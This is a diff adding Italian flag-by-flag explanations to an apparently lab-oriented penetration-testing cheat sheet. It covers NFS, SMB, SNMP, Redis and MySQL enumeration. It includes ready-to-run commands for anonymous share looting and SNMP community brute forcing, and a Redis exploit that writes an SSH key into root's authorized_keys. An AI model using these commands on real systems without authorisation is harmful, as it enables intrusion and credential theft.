@@ -173,10 +173,17 @@ sudo nmap -sU --top-ports 20 -Pn -oN scans/udp.nmap $IP
 # --- NFS (Porta 2049 / 111) ---
 # Mostra le share esportate
 #> Primo check NFS: elenca cosa è condiviso e con che percorso, prima di montare qualcosa
+#- showmount : interroga il servizio mountd di NFS
+#- -e : mostra la lista delle share esportate ('export list') dell'host
 showmount -e $IP
 
 # Monta la share localmente in /mnt/nfs
 #> Monti lo share come se fosse una cartella locale: sfoglialo cercando chiavi SSH, backup e file sensibili
+#- mount -t nfs : monta un filesystem di tipo NFS
+#- -o nolock : disabilita il file locking (evita blocchi quando lockd non è raggiungibile)
+#- -o vers=3 : forza NFS versione 3 (spesso senza autenticazione utente)
+#- $IP:/share : host remoto e percorso della share da montare
+#- /mnt/nfs : punto di mount locale dove sfogliare i file
 sudo mkdir -p /mnt/nfs && sudo mount -t nfs -o nolock,vers=3 $IP:/share /mnt/nfs
 
 # Se in /etc/exports è presente no_root_squash, montando la share come root da Kali:
@@ -189,14 +196,24 @@ sudo mkdir -p /mnt/nfs && sudo mount -t nfs -o nolock,vers=3 $IP:/share /mnt/nfs
 # --- SMB / Samba (Porta 445 / 139) ---
 # Lista share con login anonimo
 #> Primo test SMB: scopri quali share esistono senza alcuna credenziale
+#- smbclient : client SMB/CIFS della suite Samba
+#- -L //$IP : elenca ('list') le share condivise dall'host
+#- -N : nessuna password (tentativo di sessione nulla/anonima)
 smbclient -L //$IP -N
 
 # Connessione interattiva anonima
 #> Entra nello share in modalità interattiva per sfogliarlo manualmente file per file
+#- //$IP/share : host e nome della share a cui connettersi
+#- -N : sessione anonima senza password
 smbclient //$IP/share -N
 
 # Download ricorsivo di tutti i file della share in files/
 #> Scarica tutto in blocco invece di navigare a mano: più veloce per poi cercare credenziali offline
+#- -N : sessione anonima senza password
+#- -c "..." : esegue i comandi indicati senza entrare in modalità interattiva
+#- prompt OFF : disattiva la conferma per ogni file (download non interattivo)
+#- recurse ON : scende ricorsivamente in tutte le sottocartelle
+#- mget * : scarica ('get') tutti i file corrispondenti
 smbclient //$IP/share -N -c "prompt OFF; recurse ON; mget *"
 ```
 
@@ -204,14 +221,24 @@ smbclient //$IP/share -N -c "prompt OFF; recurse ON; mget *"
 # --- SNMP (Porta 161 UDP) ---
 # Identifica la community string valida
 #> La community è come una password SNMP: senza quella (spesso 'public') non puoi interrogare nulla
+#- onesixtyone : brute-forcer veloce di community string SNMP
+#- -c <file> : wordlist di community string da provare
+#- $IP : host SNMP bersaglio
 onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt $IP
 
 # Dump lista processi in esecuzione
 #> Gli argomenti dei processi mostrati qui nascondono spesso credenziali passate in chiaro sulla riga di comando
+#- snmpwalk : interroga ricorsivamente un sottoalbero di OID SNMP
+#- -v2c : usa SNMP versione 2c
+#- -c public : community string (qui 'public', la più comune)
+#- 1.3.6.1.2.1.25.4.2.1.2 : OID della tabella dei processi in esecuzione (HOST-RESOURCES-MIB)
 snmpwalk -v2c -c public $IP 1.3.6.1.2.1.25.4.2.1.2
 
 # Dump comandi personalizzati eseguiti da SNMP
 #> Alcuni demoni espongono via SNMP l'output di comandi custom configurati dall'amministratore: vale la pena controllare
+#- -v2c : usa SNMP versione 2c
+#- -c public : community string
+#- 1.3.6.1.4.1.2021.50 : OID dei comandi 'extend' personalizzati (UCD-SNMP-MIB)
 snmpwalk -v2c -c public $IP 1.3.6.1.4.1.2021.50
 ```
 
@@ -219,18 +246,29 @@ snmpwalk -v2c -c public $IP 1.3.6.1.4.1.2021.50
 # --- Redis (Porta 6379) ---
 # Test rapido di connessione senza credenziali
 #> Redis spesso non ha autenticazione: un PONG qui conferma accesso completo e immediato al servizio
+#- redis-cli : client a riga di comando di Redis
+#- -h $IP : host Redis a cui connettersi
+#- ping : comando di test; risponde 'PONG' se il server è raggiungibile e aperto
 redis-cli -h $IP ping
 
 # Informazioni su versione del demone e database
 #> La versione esatta serve a cercare CVE specifiche note per quella build di Redis
+#- -h $IP : host Redis
+#- info : stampa versione, configurazione e statistiche del server
 redis-cli -h $IP info
 
 # Lista tutte le chiavi memorizzate
 #> I dati salvati in Redis (sessioni, cache, config) possono contenere credenziali riusabili
+#- -h $IP : host Redis
+#- keys '*' : elenca tutte le chiavi presenti (pattern '*' = qualsiasi)
 redis-cli -h $IP keys '*'
 
 # Scrittura chiave SSH pubblica su Redis non protetto
 #> Redis senza auth può scrivere file arbitrari: forzi il salvataggio di un valore come authorized_keys di root → SSH diretto come root
+#- -x set crackit : crea la chiave 'crackit' leggendone il valore da stdin (-x)
+#- config set dir /root/.ssh/ : sposta la cartella di salvataggio del DB in .ssh di root
+#- config set dbfilename authorized_keys : rinomina il file del DB in authorized_keys
+#- save : scrive su disco, materializzando la tua chiave pubblica come authorized_keys
 (echo -e "\n\n"; cat ~/.ssh/htb.pub; echo -e "\n\n") > /tmp/ssh.txt
 redis-cli -h $IP -x set crackit < /tmp/ssh.txt
 redis-cli -h $IP config set dir /root/.ssh/
@@ -242,14 +280,26 @@ redis-cli -h $IP save
 # --- MySQL / MariaDB (Porta 3306) ---
 # Test login root senza password
 #> Molte installazioni di sviluppo lasciano root senza password: il primo test da provare sempre
+#- mysql : client a riga di comando di MySQL/MariaDB
+#- -h $IP : host del database
+#- -u root : utente con cui autenticarsi
+#- --password="" : password vuota (test dell'account root senza password)
+#- -e "..." : esegue la query indicata e termina (non entra in modalità interattiva)
 mysql -h $IP -u root --password="" -e "SHOW DATABASES;"
 
 # Query ricognizione universale schema di tabelle e colonne
 #> Mappa tutte le tabelle/colonne di ogni database applicativo in una sola query: individua subito dove cercare credenziali
+#- -h $IP : host del database
+#- -u $USER : utente
+#- -p$PASS : password attaccata al flag (senza spazio, come richiede mysql)
+#- -e "SELECT ... information_schema.columns" : interroga il catalogo per listare tabelle/colonne
 mysql -h $IP -u $USER -p$PASS -e "SELECT table_schema, table_name, column_name FROM information_schema.columns WHERE table_schema NOT IN ('information_schema','mysql','performance_schema','sys');"
 
 # Se il client mysql non è installato sulla tua macchina: one-liner Python3 con pymysql
 #> pymysql è spesso già presente (dipendenza comune di app web Python): niente bisogno di apt install mysql-client
+#- python3 -c "..." : esegue lo script Python inline
+#- pymysql.connect(host,user,password) : apre la connessione al database
+#- cur.execute / fetchall : lancia la query e stampa tutte le righe risultanti
 python3 -c "import pymysql,sys; c=pymysql.connect(host='$IP',user='root',password=''); cur=c.cursor(); cur.execute('SHOW DATABASES;'); [print(r) for r in cur.fetchall()]"
 ```
 
